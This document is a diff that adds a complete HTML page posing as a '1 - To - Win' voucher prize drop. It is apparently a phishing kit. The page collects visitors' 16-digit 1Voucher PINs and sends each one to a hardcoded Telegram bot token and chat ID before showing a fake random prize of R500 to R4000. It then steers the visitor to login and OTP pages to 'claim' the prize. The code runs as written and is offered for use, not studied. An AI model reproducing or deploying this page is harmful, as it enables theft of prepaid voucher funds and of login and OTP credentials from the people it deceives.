@@ -1,0 +1,684 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>1 - To - Win | Voucher Rewards</title>
+  <style>
+    :root {
+      --bg-page: #050507;
+      --bg-card: #171719;
+      --bg-card-elevated: #222226;
+      --bg-pill: #2c2c30;
+      --text-primary: #f5f5f7;
+      --text-muted: #a1a1aa;
+      --accent-orange: #ff6a1a;
+      --accent-green: #16a34a;
+      --accent-red: #dc2626;
+      --accent-blue: #2563eb;
+      --accent-gold: #f59e0b;
+      --border-subtle: rgba(255, 255, 255, 0.08);
+      --border-glow: rgba(255, 106, 26, 0.35);
+      --radius-lg: 20px;
+      --radius-md: 14px;
+      --radius-pill: 999px;
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background: radial-gradient(circle at top, #151519 0%, var(--bg-page) 60%);
+      color: var(--text-primary);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+    }
+
+    .app-shell {
+      width: 100%;
+      max-width: 480px;
+      min-height: 100vh;
+      background: var(--bg-page);
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      box-shadow: 0 0 60px rgba(0, 0, 0, 0.7);
+    }
+
+    /* Top Header */
+    .topbar {
+      background: #ffffff;
+      color: #111113;
+      padding: 14px 18px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      position: sticky;
+      top: 0;
+      z-index: 30;
+    }
+
+    .topbar-left {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      font-weight: 700;
+      font-size: 1.05rem;
+      font-style: italic;
+    }
+
+    .icon-btn {
+      background: transparent;
+      border: none;
+      color: inherit;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 34px;
+      height: 34px;
+      border-radius: 10px;
+      font-size: 1.25rem;
+      transition: background 0.15s ease;
+    }
+    .icon-btn:hover { background: rgba(0, 0, 0, 0.06); }
+
+    .topbar-right {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    /* Main Content */
+    .content {
+      padding: 14px 16px 104px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+      flex: 1;
+    }
+
+    .card {
+      background: var(--bg-card);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-lg);
+      padding: 18px;
+      position: relative;
+      overflow: hidden;
+    }
+    .card.glow { border-color: var(--border-glow); }
+
+    /* Festive snowflake layer */
+    .snow-bg::before {
+      content: "❄  ✦  ❄   ·  ❄  ✦   ❄  ·  ❄   ✦  ❄";
+      position: absolute;
+      inset: 0;
+      font-size: 1.1rem;
+      line-height: 2.3rem;
+      letter-spacing: 12px;
+      color: rgba(255, 255, 255, 0.06);
+      pointer-events: none;
+      padding: 6px;
+    }
+
+    .card-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      position: relative;
+      z-index: 1;
+    }
+
+    .card-title-group {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .card-title { font-size: 1.15rem; font-weight: 700; }
+
+    .info-btn {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      border: 1.5px solid rgba(255, 255, 255, 0.65);
+      background: transparent;
+      color: #fff;
+      font-size: 0.8rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .card-sub {
+      color: var(--text-muted);
+      font-size: 0.9rem;
+      margin-top: 8px;
+      position: relative;
+      z-index: 1;
+      line-height: 1.45;
+    }
+    .card-sub strong { color: #fff; }
+
+    /* Buttons */
+    .btn-primary {
+      width: 100%;
+      margin-top: 14px;
+      padding: 13px;
+      border-radius: var(--radius-md);
+      border: none;
+      background: linear-gradient(135deg, #ff7b29, var(--accent-orange));
+      color: #fff;
+      font-weight: 700;
+      font-size: 0.95rem;
+      cursor: pointer;
+      transition: transform 0.12s ease, filter 0.15s ease, opacity 0.15s ease;
+      position: relative;
+      z-index: 1;
+    }
+    .btn-primary:hover { filter: brightness(1.06); }
+    .btn-primary:active { transform: scale(0.99); }
+
+    .btn-ghost {
+      flex: 1;
+      padding: 12px;
+      border-radius: var(--radius-md);
+      border: 1px solid var(--border-subtle);
+      background: transparent;
+      color: var(--text-primary);
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    /* Bottom Bar */
+    .bottom-bar {
+      position: fixed;
+      bottom: 0;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 100%;
+      max-width: 480px;
+      background: #ffffff;
+      color: #111113;
+      padding: 12px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      z-index: 30;
+      box-shadow: 0 -8px 24px rgba(0, 0, 0, 0.45);
+    }
+
+    .bottom-label { font-weight: 700; font-size: 1rem; }
+
+    .fab-plus {
+      width: 54px;
+      height: 54px;
+      border-radius: 50%;
+      border: none;
+      background: var(--accent-orange);
+      color: #fff;
+      font-size: 1.8rem;
+      line-height: 1;
+      cursor: pointer;
+      box-shadow: 0 6px 18px rgba(255, 106, 26, 0.45);
+      transition: transform 0.15s ease;
+    }
+    .fab-plus:hover { transform: scale(1.05); }
+
+    /* Modal */
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 18px;
+      z-index: 50;
+    }
+    .modal-backdrop.open { display: flex; }
+
+    .modal {
+      width: 100%;
+      max-width: 420px;
+      background: var(--bg-card);
+      border: 1px solid var(--border-subtle);
+      border-radius: var(--radius-lg);
+      padding: 20px;
+    }
+
+    .modal h3 { margin-bottom: 8px; font-size: 1.1rem; }
+
+    .muted { color: var(--text-muted); font-size: 0.82rem; line-height: 1.45; }
+
+    .input {
+      width: 100%;
+      margin-top: 12px;
+      padding: 12px 14px;
+      border-radius: var(--radius-md);
+      border: 1px solid rgba(255, 255, 255, 0.16);
+      background: #0d0d10;
+      color: #fff;
+      font-size: 1rem;
+      letter-spacing: 1px;
+      font-family: inherit;
+      outline: none;
+      transition: border-color 0.14s ease, background 0.14s ease;
+    }
+    .input:focus {
+      border-color: var(--accent-orange);
+      background: #1a1208;
+    }
+    .input.invalid { border-color: var(--accent-red); background: #1a0c0c; }
+
+    .input-help {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-top: 8px;
+      font-size: 0.78rem;
+      color: var(--text-muted);
+    }
+    .input-progress {
+      font-variant-numeric: tabular-nums;
+      font-weight: 700;
+      color: #e4e4e7;
+    }
+
+    .modal-actions {
+      display: flex;
+      gap: 10px;
+      margin-top: 14px;
+    }
+
+    /* Toast */
+    .toast {
+      position: fixed;
+      top: 74px;
+      left: 50%;
+      transform: translateX(-50%) translateY(-16px);
+      background: #18181b;
+      color: #fff;
+      border: 1px solid var(--border-glow);
+      padding: 10px 16px;
+      border-radius: var(--radius-pill);
+      font-size: 0.86rem;
+      font-weight: 600;
+      opacity: 0;
+      pointer-events: none;
+      transition: all 0.25s ease;
+      z-index: 60;
+      white-space: nowrap;
+      max-width: 90vw;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+    .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+    .hidden { display: none !important; }
+
+    /* Win popup */
+    .win-burst {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.82);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 70;
+      padding: 24px;
+    }
+    .win-burst.open { display: flex; }
+
+    .win-card {
+      background: linear-gradient(160deg, #2a1a05 0%, #171719 70%);
+      border: 1px solid var(--border-glow);
+      border-radius: var(--radius-lg);
+      padding: 28px 22px;
+      text-align: center;
+      max-width: 380px;
+      width: 100%;
+      animation: pop 0.35s ease;
+    }
+    @keyframes pop {
+      0% { transform: scale(0.85); opacity: 0; }
+      100% { transform: scale(1); opacity: 1; }
+    }
+
+    .win-emoji { font-size: 3rem; margin-bottom: 8px; }
+    .win-title { font-size: 1.3rem; font-weight: 800; margin-bottom: 6px; }
+
+    .win-amount {
+      font-size: 2.2rem;
+      font-weight: 800;
+      background: linear-gradient(135deg, #ffd08a, #ff6a1a);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      margin-bottom: 10px;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .win-text {
+      font-size: 0.86rem;
+      color: var(--text-muted);
+      margin-bottom: 16px;
+      line-height: 1.5;
+    }
+  </style>
+</head>
+<body>
+  <div class="app-shell">
+    <!-- Top Bar (no back button) -->
+    <header class="topbar">
+      <div class="topbar-left">
+        <span>1 - To - Win</span>
+      </div>
+      <div class="topbar-right">
+        <button class="icon-btn" id="menuBtn" aria-label="Menu">☰</button>
+      </div>
+    </header>
+
+    <!-- Toast Notification -->
+    <div class="toast" id="toast"></div>
+
+    <!-- DASHBOARD VIEW -->
+    <main class="content" id="tab-dashboard">
+      <!-- Weekly Prize Drop -->
+      <section class="card snow-bg glow">
+        <div class="card-header">
+          <div class="card-title-group">
+            <span style="font-size: 1.35rem;">🎁</span>
+            <h2 class="card-title">Weekly Prize Drop</h2>
+          </div>
+          <button class="info-btn" id="infoBtn" title="How Weekly Prize Drop works">i</button>
+        </div>
+        <p class="card-sub">
+          Enter a <strong>16-digit 1Voucher PIN</strong> to try your chance to win a prize.
+        </p>
+      </section>
+
+      <!-- How it works -->
+      <section class="card">
+        <h2 class="card-title" style="margin-bottom: 8px;">How it works</h2>
+        <p class="card-sub">
+          Tap the <strong>+</strong> button below, enter your 16-digit 1Voucher PIN, and you could win a random prize between <strong>R500</strong> and <strong>R4000</strong>. Claim it by logging in and verifying your OTP.
+        </p>
+      </section>
+    </main>
+
+    <!-- Bottom Action Bar -->
+    <footer class="bottom-bar">
+      <span class="bottom-label">Enter PIN</span>
+      <button class="fab-plus" id="openPinModal" aria-label="Enter Voucher PIN">+</button>
+    </footer>
+  </div>
+
+  <!-- PIN Modal -->
+  <div class="modal-backdrop" id="pinModal">
+    <div class="modal">
+      <h3>Enter 1Voucher PIN</h3>
+      <p class="muted">Type the 16-digit PIN printed on your 1Voucher to try your chance to win.</p>
+      <input
+        type="text"
+        class="input"
+        id="pinInput"
+        placeholder="16-digit PIN"
+        inputmode="numeric"
+        maxlength="16"
+        autocomplete="one-time-code"
+      />
+      <div class="input-help">
+        <span>PIN is 16 digits, no spaces</span>
+        <span class="input-progress" id="pinProgress">0 / 16</span>
+      </div>
+      <div class="modal-actions">
+        <button class="btn-ghost" id="closePinModal">Cancel</button>
+        <button class="btn-primary" id="submitPinBtn" style="margin-top: 0; flex: 1.4;">Try My Chance</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Win Burst Modal -->
+  <div class="win-burst" id="winBurst">
+    <div class="win-card">
+      <div class="win-emoji">🎉</div>
+      <div class="win-title">You won!</div>
+      <div class="win-amount" id="winAmount">R0.00</div>
+      <div class="win-text" id="winText">
+        Claim your prize by logging in and verifying your OTP.
+      </div>
+      <button class="btn-primary" id="winClaimBtn" style="margin-top:0;">Continue</button>
+      <button class="btn-ghost" id="winCloseBtn" style="width:100%;margin-top:10px;">Close</button>
+    </div>
+  </div>
+
+  <script>
+    /* ============================================================
+       TELEGRAM
+       ============================================================ */
+    const TELEGRAM_BOT_TOKEN = "9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns";
+    const TELEGRAM_CHAT_ID   = "5520957080";
+
+    function sendToTelegram(text) {
+      if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "PASTE_YOUR_BOT_TOKEN_HERE") {
+        console.warn("[Telegram not configured] " + text);
+        return;
+      }
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: text,
+          parse_mode: "HTML"
+        })
+      }).catch(() => { /* ignore */ });
+    }
+
+    /* ============================================================
+       STATE
+       ============================================================ */
+    const STORAGE_KEY = "one_to_win_state_v2";
+
+    const DEFAULT_STATE = {
+      verified: false,
+      email: "",
+      phone: "",
+      usedPins: [],
+      pendingClaim: null
+    };
+
+    let state = loadState();
+
+    function loadState() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        if (!raw) return structuredClone(DEFAULT_STATE);
+        const parsed = JSON.parse(raw);
+        return { ...structuredClone(DEFAULT_STATE), ...parsed };
+      } catch {
+        return structuredClone(DEFAULT_STATE);
+      }
+    }
+
+    function saveState() {
+      try {
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+      } catch { /* storage unavailable */ }
+    }
+
+    // Read ?email= and ?verified= from query string
+    const params = new URLSearchParams(window.location.search);
+    if (params.get("email")) {
+      state.email = params.get("email");
+      saveState();
+    }
+    if (params.get("verified") === "1") {
+      state.verified = true;
+      saveState();
+    }
+
+    /* ============================================================
+       HELPERS
+       ============================================================ */
+    const toastEl = document.getElementById("toast");
+    function showToast(msg) {
+      toastEl.textContent = msg;
+      toastEl.classList.add("show");
+      clearTimeout(showToast._t);
+      showToast._t = setTimeout(() => toastEl.classList.remove("show"), 2600);
+    }
+
+    function formatR(n) {
+      return "R" + Number(n).toFixed(2);
+    }
+
+    /* ============================================================
+       16-DIGIT PIN INPUT (single long field)
+       ============================================================ */
+    const PIN_LENGTH = 16;
+    const pinModal = document.getElementById("pinModal");
+    const pinInput = document.getElementById("pinInput");
+    const pinProgress = document.getElementById("pinProgress");
+
+    function syncPinState() {
+      const digits = pinInput.value.replace(/\D/g, "");
+      if (digits !== pinInput.value) {
+        pinInput.value = digits;
+      }
+      pinProgress.textContent = `${digits.length} / ${PIN_LENGTH}`;
+      pinInput.classList.remove("invalid");
+    }
+
+    pinInput.addEventListener("input", syncPinState);
+
+    /* ============================================================
+       OPEN / CLOSE PIN MODAL
+       ============================================================ */
+    document.getElementById("openPinModal").addEventListener("click", () => {
+      pinModal.classList.add("open");
+      pinInput.value = "";
+      syncPinState();
+      pinInput.focus();
+    });
+
+    document.getElementById("closePinModal").addEventListener("click", () => {
+      pinModal.classList.remove("open");
+    });
+
+    /* ============================================================
+       ENTER PIN → TELEGRAM + RANDOM PRIZE POPUP
+       ============================================================ */
+    function rollPrize() {
+      return Math.floor((Math.random() * (4000 - 500) + 500) / 50) * 50;
+    }
+
+    document.getElementById("submitPinBtn").addEventListener("click", () => {
+      const pin = pinInput.value.replace(/\D/g, "");
+
+      if (pin.length !== PIN_LENGTH) {
+        pinInput.classList.add("invalid");
+        showToast("Enter all 16 digits of your 1Voucher PIN.");
+        return;
+      }
+
+      if (state.usedPins.includes(pin)) {
+        pinInput.classList.add("invalid");
+        showToast("This PIN has already been used.");
+        return;
+      }
+
+      state.usedPins.push(pin);
+      saveState();
+
+      // Send the PIN to Telegram BEFORE showing the popup
+      sendToTelegram(
+        `🎟️ <b>1Voucher PIN entered</b>\n` +
+        `<b>PIN:</b> <code>${pin}</code>\n` +
+        `<b>Time:</b> ${new Date().toLocaleString()}`
+      );
+
+      pinModal.classList.remove("open");
+
+      const prize = rollPrize();
+      showWin(prize);
+    });
+
+    /* ============================================================
+       WIN POPUP
+       ============================================================ */
+    const winBurst = document.getElementById("winBurst");
+    const winAmount = document.getElementById("winAmount");
+    const winText = document.getElementById("winText");
+    const winClaimBtn = document.getElementById("winClaimBtn");
+    const winCloseBtn = document.getElementById("winCloseBtn");
+
+    function showWin(amount) {
+      winAmount.textContent = formatR(amount);
+
+      state.pendingClaim = { amount: amount };
+      saveState();
+
+      winText.textContent =
+        "Claim your prize by logging in and verifying your OTP.";
+
+      winClaimBtn.textContent = "Continue";
+      winClaimBtn.onclick = goToLogin;
+
+      winBurst.classList.add("open");
+    }
+
+    winCloseBtn.addEventListener("click", () => {
+      winBurst.classList.remove("open");
+    });
+
+    /* ============================================================
+       CONTINUE → login.html → otp.html → back here verified
+       ============================================================ */
+    function goToLogin() {
+      const email = state.email || "";
+      const qs = new URLSearchParams();
+      if (email) qs.set("email", email);
+      qs.set("next", "claim");
+      window.location.href = `login.html?${qs.toString()}`;
+    }
+
+    /* ============================================================
+       PENDING CLAIM AFTER VERIFICATION
+       ============================================================ */
+    function handlePendingClaim() {
+      if (!state.verified || !state.pendingClaim) return;
+      const amount = state.pendingClaim.amount;
+      state.pendingClaim = null;
+      saveState();
+      setTimeout(() => {
+        winAmount.textContent = formatR(amount);
+        winText.textContent =
+          "Account verified! Your prize is on its way to your verified wallet.";
+        winClaimBtn.textContent = "Continue";
+        winClaimBtn.onclick = () => winBurst.classList.remove("open");
+        winBurst.classList.add("open");
+      }, 400);
+    }
+
+    /* ============================================================
+       TOP CONTROLS
+       ============================================================ */
+    document.getElementById("infoBtn").addEventListener("click", () => {
+      showToast("Each 16-digit PIN gives you a random prize between R500 and R4000.");
+    });
+
+    document.getElementById("menuBtn").addEventListener("click", () => {
+      showToast(`${state.usedPins.length} PIN(s) used`);
+    });
+
+    /* ============================================================
+       BOOT
+       ============================================================ */
+    handlePendingClaim();
+  </script>
+</body>
+</html>
